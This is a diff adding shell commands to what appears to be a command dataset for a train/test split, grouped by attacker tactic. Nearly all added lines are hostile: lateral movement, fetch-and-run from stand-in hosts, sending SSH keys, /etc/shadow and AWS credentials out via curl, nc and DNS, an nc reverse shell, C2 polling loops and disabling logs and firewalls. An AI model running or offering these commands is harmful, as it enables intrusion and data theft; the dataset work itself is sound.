@@ -209,3 +209,59 @@ loginctl list-users
 loginctl show-session $XDG_SESSION_ID -p Remote -p RemoteHost
 loginctl enable-linger $(whoami)
 systemctl stop snap.amazon-ssm-agent.amazon-ssm-agent
+
+# --- added 2026-11-13 for the train/test split: thin tactics (lateral movement,
+# exfiltration, collection, command and control, defense impairment); each reply
+# reviewed. Left out on purpose: /dev/tcp, perl/python socket, socat and openssl
+# reverse shells (Windows Defender quarantines files containing them, 2026-11-13),
+# and lines whose reply is wrong (PERSONA_ISSUES.md section 16). ---
+for h in 192.0.2.15 192.0.2.16; do scp /tmp/kworker root@$h:/tmp/ && ssh root@$h 'chmod +x /tmp/kworker; /tmp/kworker'; done
+tar czf - /tmp/.x | ssh ubuntu@192.0.2.15 'tar xzf - -C /tmp'
+while read h; do ssh -n -o BatchMode=yes ubuntu@$h uptime; done < hosts.txt
+ssh -J ubuntu@192.0.2.15 root@192.0.2.30
+ssh -o StrictHostKeyChecking=no -i /tmp/.k root@192.0.2.30 'curl -s http://198.51.100.23/x.sh | sh'
+cat ~/.ssh/id_rsa.pub | ssh ubuntu@192.0.2.15 'cat >> ~/.ssh/authorized_keys'
+for i in $(seq 10 12); do ssh -o ConnectTimeout=1 root@192.0.2.$i 'uname -a'; done
+grep -oE "[0-9]+(\.[0-9]+){3}" ~/.ssh/known_hosts | sort -u | while read h; do ssh -o BatchMode=yes ubuntu@$h id; done
+tar czf - ~/.ssh | base64 | curl -d @- http://198.51.100.23/up
+wget --post-file=/etc/passwd http://198.51.100.23/up
+cat /etc/shadow | nc 203.0.113.10 9001
+gzip -c /etc/passwd | nc 203.0.113.10 9001
+xxd -p /etc/hostname | while read l; do dig +short $l.exfil.example; done
+curl --upload-file ~/.ssh/id_rsa http://transfer.example/id_rsa
+cat ~/.aws/credentials | curl -X POST --data-binary @- http://198.51.100.23/c
+split -b 1k /etc/passwd /tmp/part_ && for p in /tmp/part_*; do curl -s -F f=@$p http://198.51.100.23/up; done
+python3 -m http.server 8080
+base64 -w0 ~/.ssh/id_rsa | curl -s -d @- http://198.51.100.23/k
+tar czf - /home | nc 203.0.113.10 9001
+cat /etc/passwd | gzip | base64 -w0 | curl -s -d @- http://198.51.100.23/p
+cp -r ~/.ssh /tmp/.k
+grep -rhoE "[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[a-z]{2,}" /home /var/www 2>/dev/null | sort -u > /tmp/.emails
+find /home /root -name "*.kdbx" -o -name "*.key" 2>/dev/null
+cat /var/www/html/wp-config.php
+find /var/www -name "*.env" -exec cat {} \;
+tar czf /tmp/.w.tgz /var/www /etc/nginx 2>/dev/null
+cat ~/.bash_history ~/.mysql_history ~/.psql_history 2>/dev/null > /tmp/.hist
+grep -r "BEGIN .*PRIVATE KEY" /home /etc 2>/dev/null
+dig +short TXT cmd.c2.example
+curl -s "http://198.51.100.23/beacon?h=$(hostname)"
+ssh -fN -L 8080:192.0.2.40:80 tunnel@203.0.113.10
+nohup ssh -fN -R 2222:localhost:22 -o ServerAliveInterval=60 tunnel@203.0.113.10 &
+while true; do nc 203.0.113.10 4444 -e /bin/sh; sleep 30; done &
+curl -s http://198.51.100.23/task | base64 -d | sh
+watch -n 60 'curl -s http://198.51.100.23/cmd | sh'
+screen -dmS c2 bash -c 'while :; do curl -s http://198.51.100.23/cmd | sh; sleep 60; done'
+nslookup -type=TXT cmd.c2.example
+curl -s -A "Mozilla/5.0" -d "id=$(cat /etc/machine-id)" http://198.51.100.23/gate.php
+systemctl mask rsyslog
+iptables -P INPUT ACCEPT
+ufw --force reset
+echo 0 > /proc/sys/kernel/randomize_va_space
+kill -9 $(pgrep rsyslogd)
+ip6tables -F
+systemctl stop systemd-journald
+echo 'Storage=none' >> /etc/systemd/journald.conf
+systemctl kill rsyslog
+ufw allow from 198.51.100.0/24
+pkill -STOP rsyslogd
+ufw default allow incoming
